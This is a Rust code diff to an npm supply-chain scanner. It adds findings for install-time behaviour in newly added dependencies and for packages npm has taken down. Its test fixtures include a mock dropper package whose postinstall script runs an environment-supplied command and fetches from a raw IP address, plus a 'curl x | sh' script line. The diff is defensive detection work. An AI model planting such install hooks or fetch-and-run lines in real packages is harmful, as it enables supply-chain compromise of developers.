@@ -281,13 +281,7 @@ pub fn diff_npm(old: &PackageAnalysis, new: &PackageAnalysis) -> Report {
     diff_dependencies(old, new, &mut findings);
     diff_registry(old, new, &mut findings);
     let files = diff_files(old, new, &mut findings);
-    findings.sort_by(|a, b| {
-        b.severity
-            .cmp(&a.severity)
-            .then_with(|| a.tier.cmp(&b.tier))
-            .then_with(|| a.file.cmp(&b.file))
-            .then_with(|| a.line.cmp(&b.line))
-    });
+    sort_findings(&mut findings);
     Report {
         ecosystem: "npm",
         old: old.id.clone(),
@@ -295,6 +289,100 @@ pub fn diff_npm(old: &PackageAnalysis, new: &PackageAnalysis) -> Report {
         files,
         findings,
     }
+}
+
+/// Most severe first, then most automatic, then by place.
+pub fn sort_findings(findings: &mut [Finding]) {
+    findings.sort_by(|a, b| {
+        b.severity
+            .cmp(&a.severity)
+            .then_with(|| a.tier.cmp(&b.tier))
+            .then_with(|| a.file.cmp(&b.file))
+            .then_with(|| a.line.cmp(&b.line))
+    });
+}
+
+/// What a dependency the new version adds does on install, as findings against the parent.
+///
+/// `name` is the dependency's key in package.json, `dep` the version npm would install. Only
+/// install-time behavior counts: the dependency's install hooks and the code they reach. Its
+/// own dependencies are not followed (one level deep).
+///
+/// The dependency isn't changing, it is arriving with this behavior, so a finding here is
+/// HIGH at most; CRITICAL stays for a package's own code turning on install. A new native
+/// build (a known helper command, or `binding.gyp`) is MEDIUM.
+pub fn new_dependency_findings(name: &str, dep: &PackageAnalysis) -> Vec<Finding> {
+    let empty = PackageAnalysis {
+        id: PackageId {
+            name: dep.id.name.clone(),
+            version: "0.0.0".into(),
+        },
+        hooks: Vec::new(),
+        files: BTreeMap::new(),
+        dependencies: BTreeMap::new(),
+        registry: None,
+        hook_lookalikes: Vec::new(),
+    };
+    let label = if name == dep.id.name {
+        format!("`{name}@{}`", dep.id.version)
+    } else {
+        format!("`{name}` (`{}@{}`)", dep.id.name, dep.id.version)
+    };
+    let native_build = |f: &Finding| {
+        f.rule == "npm.install-hook.added"
+            && (f.file.as_deref() == Some("binding.gyp")
+                || f.snippet.as_deref().is_some_and(npm::is_known_build_helper))
+    };
+    diff_npm(&empty, dep)
+        .findings
+        .into_iter()
+        .filter(|f| {
+            f.tier == Some(Tier::Install)
+                && f.severity >= Severity::Medium
+                && !f.rule.starts_with("npm.dependency.")
+        })
+        .map(|mut f| {
+            f.severity = if native_build(&f) {
+                Severity::Medium
+            } else {
+                f.severity.min(Severity::High)
+            };
+            f.rule = format!("dependency.{}", f.rule);
+            f.message = format!("In new dependency {label}: {}", f.message);
+            f.file = f.file.map(|file| format!("node_modules/{name}/{file}"));
+            f
+        })
+        .collect()
+}
+
+/// A new dependency npm has taken down for security: the version that adds it was likely
+/// published as part of the same attack.
+pub fn dependency_taken_down(name: &str, real: &str) -> Finding {
+    let which = if name == real {
+        format!("`{name}`")
+    } else {
+        format!("`{name}` (`{real}`)")
+    };
+    meta_finding(
+        "npm.dependency.taken-down",
+        Severity::High,
+        Change::Added,
+        format!(
+            "New dependency {which} has been taken down by npm: every version was replaced with the `0.0.1-security` placeholder npm publishes for malicious packages"
+        ),
+        None,
+    )
+}
+
+/// A new dependency that could not be looked inside, and why.
+pub fn dependency_not_inspected(name: &str, reason: &str) -> Finding {
+    meta_finding(
+        "npm.dependency.not-inspected",
+        Severity::Low,
+        Change::Added,
+        format!("New dependency `{name}` was not inspected: {reason}"),
+        None,
+    )
 }
 
 fn diff_hooks(old: &PackageAnalysis, new: &PackageAnalysis, out: &mut Vec<Finding>) {
@@ -816,6 +904,97 @@ mod tests {
                 r#"MEDIUM npm.dependency.changed dependencies: "pinned": "u/r#bbb""#,
             ]
         );
+    }
+
+    #[test]
+    fn new_dependency_install_behavior() {
+        let dep = |manifest: &str, files: &[(&str, &str)]| {
+            let mut tree = FileTree::new();
+            tree.insert("package.json", manifest.as_bytes().to_vec());
+            for (path, src) in files {
+                tree.insert(*path, src.as_bytes().to_vec());
+            }
+            analyze_npm(&tree).unwrap()
+        };
+        let show = |fs: &[Finding]| {
+            fs.iter()
+                .map(|f| {
+                    format!(
+                        "{} {} {}",
+                        f.severity,
+                        f.rule,
+                        f.file.as_deref().unwrap_or("-")
+                    )
+                })
+                .collect::<Vec<_>>()
+        };
+
+        // A dropper: install hook plus the code it runs. Nothing above HIGH; import-time code
+        // (index.js) and the dependency's own dependencies are not reported.
+        let dropper = dep(
+            r#"{"name":"easy-day-js","version":"1.11.22","main":"index.js",
+                "scripts":{"postinstall":"node setup.cjs"},"dependencies":{"x":"^1"}}"#,
+            &[
+                (
+                    "setup.cjs",
+                    "require('child_process').exec(process.env.CMD); fetch('http://23.254.164.92/p')",
+                ),
+                ("index.js", "fetch('https://elsewhere.example')"),
+            ],
+        );
+        let fs = new_dependency_findings("easy-day-js", &dropper);
+        let mut got = show(&fs);
+        got.sort();
+        assert_eq!(
+            got,
+            [
+                "HIGH dependency.behavior.added.exec.process node_modules/easy-day-js/setup.cjs",
+                "HIGH dependency.behavior.added.net.host node_modules/easy-day-js/setup.cjs",
+                "HIGH dependency.behavior.added.net.outbound node_modules/easy-day-js/setup.cjs",
+                "HIGH dependency.npm.install-hook.added node_modules/easy-day-js/package.json",
+            ],
+            "{fs:#?}"
+        );
+        assert!(
+            fs.iter().all(|f| f
+                .message
+                .starts_with("In new dependency `easy-day-js@1.11.22`: ")),
+            "{fs:#?}"
+        );
+
+        // Under an alias, both names are shown.
+        let fs = new_dependency_findings("dayjs", &dropper);
+        assert!(
+            fs[0]
+                .message
+                .starts_with("In new dependency `dayjs` (`easy-day-js@1.11.22`): "),
+            "{fs:#?}"
+        );
+
+        // Native builds by the standard helpers are worth a look, not an alarm.
+        let helper = dep(
+            r#"{"name":"n","version":"1.0.0","scripts":{"install":"node-gyp-build"}}"#,
+            &[],
+        );
+        assert_eq!(
+            show(&new_dependency_findings("n", &helper)),
+            ["MEDIUM dependency.npm.install-hook.added node_modules/n/package.json"]
+        );
+        let gyp = dep(
+            r#"{"name":"g","version":"1.0.0"}"#,
+            &[("binding.gyp", "{}")],
+        );
+        assert_eq!(
+            show(&new_dependency_findings("g", &gyp)),
+            ["MEDIUM dependency.npm.install-hook.added node_modules/g/binding.gyp"]
+        );
+
+        // No install hooks: nothing runs on install, nothing to report.
+        let plain = dep(
+            r#"{"name":"p","version":"1.0.0","main":"index.js","scripts":{"prepare":"curl x | sh"}}"#,
+            &[("index.js", "require('child_process').exec('ls')")],
+        );
+        assert!(new_dependency_findings("p", &plain).is_empty());
     }
 
     #[test]
